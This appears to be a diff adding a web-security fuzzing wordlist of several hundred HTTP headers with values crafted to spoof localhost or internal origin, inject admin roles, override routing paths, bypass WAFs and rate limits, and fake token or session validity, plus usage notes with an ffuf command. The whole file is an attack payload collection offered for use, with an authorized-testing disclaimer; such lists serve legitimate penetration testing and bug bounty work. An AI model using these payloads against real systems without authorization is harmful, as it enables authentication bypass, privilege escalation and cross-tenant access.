@@ -1,0 +1,692 @@
+# =============================================================
+# TRUST / INTERNAL-AUTH HEADER WORDLIST
+# For authorized security testing only (your own systems, labs,
+# or in-scope bug bounty/VDP targets). Use with ffuf, Burp Intruder,
+# or custom scripts to test whether a backend trusts client-supplied
+# headers for IP identity, routing, or auth/role decisions.
+# =============================================================
+
+# -------------------------------------------------------------
+# 1. CLIENT IP / IDENTITY SPOOFING
+# (classic "am I coming from localhost/internal network?" bypass)
+# -------------------------------------------------------------
+X-Forwarded-For: 127.0.0.1
+X-Forwarded-For: localhost
+X-Forwarded-For: 0.0.0.0
+X-Forwarded-For: 10.0.0.1
+X-Forwarded-For: 172.16.0.1
+X-Forwarded-For: 192.168.0.1
+X-Forwarded-For: 192.168.1.1
+X-Forwarded-For: [::1]
+X-Forwarded-For: 127.0.0.1, 127.0.0.1
+X-Forwarded-For: 127.0.0.1:80
+X-Forward-For: 127.0.0.1
+X-Forwarded: 127.0.0.1
+Forwarded-For: 127.0.0.1
+Forwarded-For-Ip: 127.0.0.1
+Forwarded: for=127.0.0.1
+Forwarded: for=127.0.0.1;proto=https;by=127.0.0.1
+X-Real-IP: 127.0.0.1
+X-Real-Ip: 127.0.0.1
+X-Originating-IP: 127.0.0.1
+X-Originating-Ip: [127.0.0.1]
+X-Remote-IP: 127.0.0.1
+X-Remote-Ip: 127.0.0.1
+X-Remote-Addr: 127.0.0.1
+X-Client-IP: 127.0.0.1
+X-Client-Ip: 127.0.0.1
+X-Host: 127.0.0.1
+X-Forwarded-Host: 127.0.0.1
+X-Forwarded-Server: 127.0.0.1
+X-Forwarded-By: 127.0.0.1
+X-True-IP: 127.0.0.1
+X-True-Client-IP: 127.0.0.1
+True-Client-IP: 127.0.0.1
+Client-IP: 127.0.0.1
+Cluster-Client-IP: 127.0.0.1
+X-ProxyUser-IP: 127.0.0.1
+X-Cluster-Client-IP: 127.0.0.1
+Proxy-Client-IP: 127.0.0.1
+WL-Proxy-Client-IP: 127.0.0.1
+X-Arbitrator: 127.0.0.1
+X-Originally-Forwarded-For: 127.0.0.1
+X-Original-Forwarded-For: 127.0.0.1
+X-Loopback: 127.0.0.1
+X-Backend-Ip: 127.0.0.1
+X-Server-IP: 127.0.0.1
+Via: 1.1 127.0.0.1
+Via: internal
+
+# -------------------------------------------------------------
+# 2. INTERNAL / TRUSTED-SOURCE FLAGS
+# (booleans a gateway sets after it has already verified something)
+# -------------------------------------------------------------
+X-Internal-Request: true
+X-Internal-Request: 1
+X-Internal: true
+X-Internal-Auth: true
+X-Internal-Secret: true
+X-Internal-Service: true
+X-Internal-Token: internal
+X-Is-Internal: true
+X-Is-Internal-Request: true
+X-From-Internal: true
+X-From-Gateway: true
+X-Gateway-Verified: true
+X-Gateway-Auth: true
+X-Trusted-Source: true
+X-Trusted: true
+X-Trusted-Request: true
+X-Trust-Boundary: internal
+X-Bypass-Auth: true
+X-Skip-Auth: true
+X-No-Auth: true
+X-Auth-Bypass: true
+X-Auth-Skip: true
+X-Auth-Override: true
+X-Backend-Auth: true
+X-Service-Auth: true
+X-Service-Token: internal
+X-Internal-Api-Key: internal
+X-Mesh-Verified: true
+X-Sidecar-Verified: true
+X-Zero-Trust-Verified: true
+X-Verified: true
+X-Verified-By: gateway
+X-Request-Source: internal
+X-Source: internal
+X-Origin: internal
+X-App-Source: internal
+X-Environment: internal
+X-Env: internal
+X-Internal-Env: true
+X-Healthcheck: true
+X-Monitoring: true
+X-Probe: true
+X-K8s-Probe: true
+X-Liveness-Probe: true
+X-Readiness-Probe: true
+
+# -------------------------------------------------------------
+# 3. ROLE / PRIVILEGE / IDENTITY INJECTION
+# (headers a gateway sets post-auth that the backend trusts blindly)
+# -------------------------------------------------------------
+X-User-Role: admin
+X-User-Role: administrator
+X-User-Role: superadmin
+X-Role: admin
+X-Roles: admin
+X-User-Type: admin
+X-User-Group: admin
+X-User-Is-Admin: true
+X-Is-Admin: true
+X-Is-Admin: 1
+X-Admin: true
+X-Admin: 1
+X-Administrator: true
+X-Superuser: true
+X-Superadmin: true
+X-Authenticated: true
+X-Authenticated-As: admin
+X-Authenticated-User: admin
+X-Authenticated-UserId: 1
+X-Auth-User: admin
+X-Auth-UserId: 1
+X-Auth-User-Id: 1
+X-Auth-Email: admin@internal.local
+X-Auth-Status: authenticated
+X-Auth-Result: pass
+X-Auth-Valid: true
+X-User-Id: 1
+X-UserId: 1
+X-Uid: 1
+X-User: admin
+X-Username: admin
+X-Account-Id: 1
+X-Tenant-Id: 1
+X-Tenant: default
+X-Org-Id: 1
+X-Customer-Id: 1
+X-Impersonate: admin
+X-Impersonate-User: admin
+X-Impersonation: true
+X-Sudo: true
+X-Sudo-User: admin
+X-Permission: all
+X-Permissions: *
+X-Scope: admin
+X-Access-Level: admin
+X-Privilege: admin
+X-Claims: {"role":"admin"}
+X-Jwt-Claim-Role: admin
+X-Forwarded-User: admin
+X-Forwarded-Email: admin@internal.local
+X-Forwarded-Groups: admin
+X-Forwarded-Roles: admin
+X-Forwarded-Access-Token: internal
+X-Remote-User: admin
+X-Webauth-User: admin
+
+# -------------------------------------------------------------
+# 4. PATH / ROUTING OVERRIDE
+# (used by some proxies for internal rewriting — if the backend
+# honors it directly, auth checked against one path, served another)
+# -------------------------------------------------------------
+X-Original-URL: /admin
+X-Original-URI: /admin
+X-Original-Url: /admin/
+X-Rewrite-URL: /admin
+X-Rewrite-Url: /admin
+X-Override-URL: /admin
+X-Custom-IP-Authorization: 127.0.0.1
+X-Forwarded-Uri: /admin
+X-Forwarded-Path: /admin
+X-Forwarded-Request-Uri: /admin
+X-Endpoint: /admin
+X-HTTP-Method-Override: GET
+X-HTTP-Method: GET
+X-Method-Override: GET
+X-Target-URL: /admin
+
+# -------------------------------------------------------------
+# 5. HOST HEADER / SSRF-ADJACENT INJECTION
+# (less about direct auth bypass, more about confusing which
+# "trusted" host the backend thinks it's building URLs for)
+# -------------------------------------------------------------
+X-Forwarded-Host: internal.target.local
+X-Forwarded-Host: localhost
+X-Forwarded-Host: 127.0.0.1
+X-Host: internal.target.local
+X-HTTP-Host-Override: internal.target.local
+X-Forwarded-Server: internal.target.local
+X-Forwarded-Scheme: https
+X-Forwarded-Ssl: on
+X-Forwarded-Proto: https
+Front-End-Https: on
+
+# -------------------------------------------------------------
+# 6. DEBUG / DEV / FEATURE-FLAG BACKDOORS
+# (left-over flags from dev/testing that disable security checks)
+# -------------------------------------------------------------
+X-Debug: true
+X-Debug-Mode: true
+X-Debug-Token: true
+X-Debug-Auth: true
+X-Test: true
+X-Test-Mode: true
+X-QA: true
+X-QA-Bypass: true
+X-Staging: true
+X-Dev: true
+X-Dev-Mode: true
+X-Feature-Flag-Admin: true
+X-Force-Admin: true
+X-Maintenance-Bypass: true
+X-Preview-Mode: true
+X-Api-Debug: true
+
+# -------------------------------------------------------------
+# 7. CLOUD / INFRA-SPECIFIC TRUST HEADERS
+# (platform-specific headers that identify "this came through our
+# own edge" — worth testing if target runs on these platforms)
+# -------------------------------------------------------------
+# AWS / ALB / API Gateway
+X-Amzn-Trace-Id: Root=1-00000000-000000000000000000000000
+X-Amz-Cf-Id: internal
+X-Forwarded-Elb: true
+X-Amzn-Apigateway-Api-Id: internal
+
+# Cloudflare
+CF-Connecting-IP: 127.0.0.1
+CF-Connecting-Ip: 127.0.0.1
+CF-Visitor: {"scheme":"https"}
+CF-IPCountry: US
+CF-Ray: internal
+CF-Worker: internal
+X-CF-Trusted: true
+
+# Akamai
+True-Client-IP: 127.0.0.1
+Akamai-Origin-Hop: 1
+X-Akamai-Config-Log-Detail: true
+
+# Fastly
+Fastly-Client-IP: 127.0.0.1
+Fastly-SSL: 1
+X-Fastly-Request-ID: internal
+
+# Google Cloud / GCLB
+X-Goog-IAP-JWT-Assertion: internal
+X-Cloud-Trace-Context: internal
+X-Appengine-User-IP: 127.0.0.1
+X-Appengine-Trusted-Ip-Request: 1
+
+# Azure / App Gateway / Front Door
+X-Azure-FDID: internal
+X-Azure-ClientIP: 127.0.0.1
+X-Azure-SocketIP: 127.0.0.1
+X-ARR-ClientCert: internal
+X-ARR-SSL: true
+X-MS-Client-Principal: eyJ0eXAiOiJKV1QifQ==
+X-MS-Client-Principal-Id: internal
+X-MS-Client-Principal-Name: admin
+X-MS-Token-Aad-Id-Token: internal
+
+# Kubernetes / Istio / service mesh / ingress
+X-Envoy-Internal: true
+X-Envoy-Decorator-Operation: internal
+X-Envoy-Expected-Rq-Timeout-Ms: 15000
+X-Envoy-Original-Dst-Host: internal-svc:8080
+X-B3-Sampled: 1
+X-B3-Flags: 1
+X-Istio-Attributes: internal
+X-Forwarded-Client-Cert: internal
+Kubernetes-Internal: true
+X-K8s-Internal: true
+
+# NGINX ingress / internal proxy conventions
+X-NginX-Proxy: true
+X-Proxy-Internal: true
+X-Internal-Proxy: true
+
+# Varnish / cache layer
+X-Varnish: internal
+X-Cache: internal
+
+# -------------------------------------------------------------
+# 8. MISC / LESS COMMON BUT SEEN IN THE WILD
+# -------------------------------------------------------------
+X-Api-Key: internal
+X-Api-Token: internal
+X-Internal-Call: true
+X-Server-Select: internal
+X-Backend-Server: internal
+X-App-Token: internal
+X-Platform-Internal: true
+X-Service-Name: internal-service
+X-Request-Id: internal
+X-Correlation-Id: internal
+X-Trace-Id: internal
+X-Edge-Location: internal
+X-Cdn-Loop: 1
+X-Google-Internal: true
+X-Appengine-Country: ZZ
+X-No-CDN: true
+X-Bypass-Cdn: true
+X-Bypass-Cache: true
+X-Bypass-Waf: true
+X-WAF-Bypass: true
+X-Sucuri-Cache: true
+
+# -------------------------------------------------------------
+# 9. ADDITIONAL IP / PROXY-CHAIN VARIANTS
+# (less common spellings and chain-position tricks that some
+# parsers handle inconsistently — worth trying when section 1 fails)
+# -------------------------------------------------------------
+X-Forwarded-For: 127.0.0.1, 8.8.8.8
+X-Forwarded-For: 8.8.8.8, 127.0.0.1
+X-Forwarded-For: "127.0.0.1"
+X-Forwarded-For: 127.0.0.1\n
+X-Forwarded-For: 2130706433
+X-Forwarded-For: 017700000001
+X-Forwarded-For: 0x7f000001
+X-Forwarded-For: 127.1
+X-Forwarded-For: 127.0.1
+X-Forwarded-For: localhost:80
+X-Forwarded-For-Original: 127.0.0.1
+X-Forwarded-For-IP: 127.0.0.1
+X-Forward: 127.0.0.1
+X-IP: 127.0.0.1
+X-Real-Client-IP: 127.0.0.1
+X-Client-Real-IP: 127.0.0.1
+X-Connecting-IP: 127.0.0.1
+X-Device-IP: 127.0.0.1
+X-Local-IP: 127.0.0.1
+X-Lan-IP: 127.0.0.1
+X-Wap-Profile: 127.0.0.1
+Client-Ip: 127.0.0.1
+X-Http-X-Forwarded-For: 127.0.0.1
+X-Original-Remote-Addr: 127.0.0.1
+Remote-Addr: 127.0.0.1
+REMOTE_ADDR: 127.0.0.1
+X-Real-Forwarded-For: 127.0.0.1
+
+# -------------------------------------------------------------
+# 10. JWT / TOKEN / SESSION-RELATED BYPASS HEADERS
+# (header-based auth confusion separate from the cookie/Bearer flow —
+# backends that check a header instead of, or in addition to, the token)
+# -------------------------------------------------------------
+X-Access-Token: internal
+X-Session-Token: internal
+X-Session-Id: 00000000-0000-0000-0000-000000000000
+X-Session-Valid: true
+X-Token-Valid: true
+X-Token-Verified: true
+X-JWT-Valid: true
+X-JWT-Assertion: internal
+X-Identity-Token: internal
+X-Id-Token: internal
+X-OAuth-Token: internal
+X-OAuth-Scopes: admin
+X-SSO-User: admin
+X-SSO-Verified: true
+X-SAML-Assertion: internal
+X-Login-Token: internal
+X-Signature-Valid: true
+X-Csrf-Bypass: true
+X-CSRF-Skip: true
+X-Requested-With: XMLHttpRequest
+X-No-CSRF: true
+Authorization: Bearer internal
+Authorization: Basic YWRtaW46YWRtaW4=
+Authorization: Negotiate
+Cookie: isAdmin=true
+Cookie: admin=true
+Cookie: role=admin
+Cookie: authenticated=true
+Cookie: debug=true
+
+# -------------------------------------------------------------
+# 11. RATE-LIMIT / WAF / FIREWALL TRUST BYPASS
+# (headers that make a request look like it already passed a
+# perimeter control, so downstream checks are skipped)
+# -------------------------------------------------------------
+X-RateLimit-Bypass: true
+X-Rate-Limit-Bypass: true
+X-Throttle-Bypass: true
+X-Firewall-Bypass: true
+X-Security-Bypass: true
+X-Filter-Bypass: true
+X-Scanner: false
+X-Bot: false
+X-Robot: false
+X-Crawler: false
+X-Automated-Tool: false
+X-Pentest: false
+X-Whitelisted: true
+X-Whitelist: true
+X-Allow: true
+X-Allowed: true
+X-Allow-Access: true
+X-Access-Granted: true
+X-Grant-Access: true
+X-Force-Allow: true
+X-Ignore-Waf: true
+X-Mod-Security-Bypass: true
+X-Imperva-Bypass: true
+
+# -------------------------------------------------------------
+# 12. CDN / EDGE PLATFORMS NOT ALREADY COVERED
+# -------------------------------------------------------------
+# Vercel
+X-Vercel-IP: 127.0.0.1
+X-Vercel-Forwarded-For: 127.0.0.1
+X-Vercel-Internal: true
+
+# Netlify
+X-Nf-Client-Connection-IP: 127.0.0.1
+X-Nf-Request-Id: internal
+
+# Heroku
+X-Forwarded-Port: 443
+X-Heroku-Dynamic: true
+
+# Render / Railway / generic PaaS
+X-Render-Internal: true
+X-Railway-Internal: true
+
+# Apache / Tomcat / legacy reverse proxies
+X-Tomcat-Docroot: internal
+X-Apache-Internal: true
+mod_security: off
+
+# F5 BIG-IP
+X-WA-Info: internal
+X-F5-Internal: true
+BIGipServerPool: internal
+
+# HAProxy
+X-Haproxy-Server-State: UP
+X-Unique-Id: internal
+
+# -------------------------------------------------------------
+# 13. CONTENT-NEGOTIATION / PARSER-CONFUSION HEADERS
+# (don't bypass auth directly, but can flip a backend into a
+# different code path — e.g. an internal-only API format, or a
+# legacy handler that skips checks the main one enforces)
+# -------------------------------------------------------------
+Accept: application/internal+json
+X-Requested-Format: internal
+X-Api-Version: internal
+X-Api-Version: v0
+X-Api-Version: 0
+X-Schema-Version: internal
+X-Legacy-Api: true
+X-Deprecated-Auth: true
+X-Compat-Mode: true
+Content-Type: application/internal
+
+# -------------------------------------------------------------
+# 14. API GATEWAY / MANAGEMENT-PLANE SPECIFIC
+# (Kong, Apigee, Tyk, AWS API Gateway, Zuul etc. — headers these
+# gateways attach after validating a key/plan, trusted downstream)
+# -------------------------------------------------------------
+X-Consumer-Id: 1
+X-Consumer-Username: admin
+X-Consumer-Custom-Id: admin
+X-Consumer-Groups: admin
+X-Anonymous-Consumer: false
+X-Kong-Proxy-Latency: 0
+X-Kong-Upstream-Latency: 0
+X-Kong-Admin-Token: internal
+X-Apigee-Internal: true
+X-Apigee-Proxy-Revision: internal
+X-Tyk-Authorization: internal
+X-Zuul-Filter-Executed: true
+X-Zuul-Debug: true
+X-WSO2-Internal: true
+X-Kuma-Mesh: true
+X-Nginx-Internal-Redirect: /admin
+X-Accel-Redirect: /admin
+X-Accel-Internal: /protected
+X-Sendfile: /admin
+X-LIGHTTPD-send-file: /admin
+
+# -------------------------------------------------------------
+# 15. HTTP VERB / METHOD TUNNELING AND OVERRIDE
+# (backends that let you tunnel a different verb through a header,
+# sometimes bypassing verb-based access-control rules entirely)
+# -------------------------------------------------------------
+X-HTTP-Method-Override: PUT
+X-HTTP-Method-Override: DELETE
+X-HTTP-Method-Override: PATCH
+X-Method-Override: PUT
+X-Method-Override: DELETE
+X-Method-Override: PATCH
+X-Original-Method: GET
+X-Original-HTTP-Method: GET
+X-HTTP-Verb-Override: GET
+_method: GET
+X-Transaction-Method: GET
+
+# -------------------------------------------------------------
+# 16. REFERER / ORIGIN / CSRF-ADJACENT TRUST
+# (access-control logic that keys off Referer/Origin instead of a
+# real session check — spoofable since the client fully controls them)
+# -------------------------------------------------------------
+Referer: https://internal.target.local/admin
+Referer: https://127.0.0.1/admin
+Referer: https://localhost/admin
+Referer: android-app://com.target.app
+Origin: https://internal.target.local
+Origin: null
+Origin: https://127.0.0.1
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Dest: document
+X-Requested-From: internal-app
+X-App-Origin: internal
+
+# -------------------------------------------------------------
+# 17. MOBILE APP / DEVICE-BOUND TRUST HEADERS
+# (native apps sometimes attach a header the backend treats as
+# proof of "this came from our real app," checkable without a key)
+# -------------------------------------------------------------
+X-App-Id: com.target.internal
+X-App-Secret: internal
+X-App-Version: internal
+X-Build-Type: internal
+X-Device-Trusted: true
+X-Device-Id: 00000000-0000-0000-0000-000000000000
+X-Device-Verified: true
+X-Platform: internal
+X-Client-Version: internal
+X-Client-Type: internal-tool
+X-Install-Source: internal
+X-Signed-Request: true
+X-App-Signature-Valid: true
+X-Jailbreak-Detected: false
+X-Root-Detected: false
+X-Attestation-Valid: true
+X-Play-Integrity-Valid: true
+
+# -------------------------------------------------------------
+# 18. MULTI-TENANCY / SCOPE CONFUSION (IDOR-adjacent)
+# (headers that select which tenant/account context a request runs
+# in — if trusted blindly, cross-tenant access-control bypass)
+# -------------------------------------------------------------
+X-Tenant-Override: 1
+X-Account-Override: 1
+X-Workspace-Id: 1
+X-Workspace: default
+X-Org-Override: 1
+X-Context-Id: 1
+X-Switch-Account: 1
+X-Switch-Tenant: 1
+X-Company-Id: 1
+X-Domain-Id: 1
+X-Realm: master
+X-Realm-Id: master
+X-Shard: internal
+X-Partition: internal
+X-Region-Override: internal
+
+# -------------------------------------------------------------
+# 19. LEGACY / BASIC-AUTH / BUILT-IN SERVER TRUST
+# (older app-server and middleware conventions from pre-OAuth days,
+# still found embedded in legacy internal tools)
+# -------------------------------------------------------------
+X-WebAuth-User: admin
+X-Remote-User-Data: admin
+REMOTE_USER: admin
+PHP_AUTH_USER: admin
+PHP_AUTH_PW: admin
+X-PHP-Auth-Bypass: true
+X-ASP-Auth-Bypass: true
+X-J2EE-Internal: true
+X-Servlet-Internal: true
+X-Struts-Internal: true
+X-Django-Internal: true
+X-Rails-Internal: true
+X-Express-Internal: true
+X-Spring-Internal: true
+X-Actuator-Access: true
+
+# -------------------------------------------------------------
+# 20. LOCALE / ENCODING / NORMALIZATION CONFUSION
+# (not direct bypass headers, but known to make WAFs or auth filters
+# parse a request differently than the backend does — pair with
+# payloads in sections above rather than testing alone)
+# -------------------------------------------------------------
+Accept-Charset: utf-7
+Accept-Encoding: identity
+Transfer-Encoding: chunked
+Content-Length: 0
+X-Http-Method-Override: ;GET
+X-Forwarded-For: ​127.0.0.1
+X-Forwarded-For: 127.0.0.1%00
+X-Forwarded-For: 127.0.0.1#
+X-Forwarded-For: 127.0.0.1;
+TE: trailers
+Expect: 100-continue
+
+# -------------------------------------------------------------
+# 21. MONITORING / APM / INTERNAL-TOOLING TRUST
+# (observability agents are sometimes given elevated trust by the
+# app itself — spoofing the agent's own headers skips normal checks)
+# -------------------------------------------------------------
+X-Datadog-Trace-Id: internal
+X-Datadog-Parent-Id: internal
+X-New-Relic-Id: internal
+X-NewRelic-Internal: true
+X-Sentry-Internal: true
+X-AppDynamics-Internal: true
+X-Dynatrace: internal
+X-Honeycomb-Internal: true
+X-Pagerduty-Internal: true
+X-Synthetic-Monitor: true
+X-Uptime-Check: true
+X-StatusCake: true
+X-Pingdom: true
+
+# -------------------------------------------------------------
+# 22. GRAPHQL / API-SCHEMA SPECIFIC
+# (GraphQL backends sometimes gate introspection or admin resolvers
+# behind a header check instead of real auth)
+# -------------------------------------------------------------
+X-GraphQL-Internal: true
+X-Introspection-Allowed: true
+X-Allow-Introspection: true
+X-Apollo-Internal: true
+X-Hasura-Admin-Secret: internal
+X-Hasura-Role: admin
+X-Hasura-User-Id: 1
+X-GraphQL-Operation-Internal: true
+
+# -------------------------------------------------------------
+# 23. GENERIC CATCH-ALL "FLAG-STYLE" NAMES WORTH BRUTE-FORCING
+# (naming is inconsistent across codebases — these are common verb/
+# noun combinations worth generating permutations of: prefix any
+# with X-, try with and without it, try - and _ as separators)
+# -------------------------------------------------------------
+X-Override: true
+X-Force: true
+X-Allow-Bypass: true
+X-Skip-Checks: true
+X-Skip-Validation: true
+X-Skip-Permission: true
+X-Ignore-Auth: true
+X-Disable-Auth: true
+X-Disable-Security: true
+X-Unrestricted: true
+X-Unlocked: true
+X-God-Mode: true
+X-Master-Key: internal
+X-Backdoor: true
+X-Maintenance-Mode: true
+X-Service-Mesh-Trusted: true
+X-Internal-Only: true
+X-Private-Api: true
+X-Hidden-Endpoint: true
+
+# =============================================================
+# USAGE NOTES
+# =============================================================
+# - This file is formatted as "Header-Name: value" per line so it
+#   can be split into (name, value) pairs by any script/tool.
+# - With ffuf, fuzz the whole line as the header:
+#     ffuf -u https://target/endpoint -H "FUZZ" -w trust_headers.txt -fc 401
+# - Many of these only make sense as a *name* to test with several
+#   values (true/1/127.0.0.1/admin) — vary the value too, not just
+#   presence, since some backends check for truthy strings, others
+#   check for exact "true", "1", or a specific internal token.
+# - Test headers ONE AT A TIME against a baseline unauthenticated
+#   request, then confirm manually in Burp Repeater before chaining.
+# - Always confirm target scope/authorization before testing.
+# - Sections 20-21 are low-signal / context-dependent: useful mainly
+#   as building blocks alongside the identity/role headers above,
+#   not as standalone bypass attempts.
+# - Section 23 is explicitly a naming-permutation seed list, not a
+#   claim that each literal header exists anywhere — generate
+#   variants (case, separator, prefix) from it rather than treating
+#   it as exhaustive.
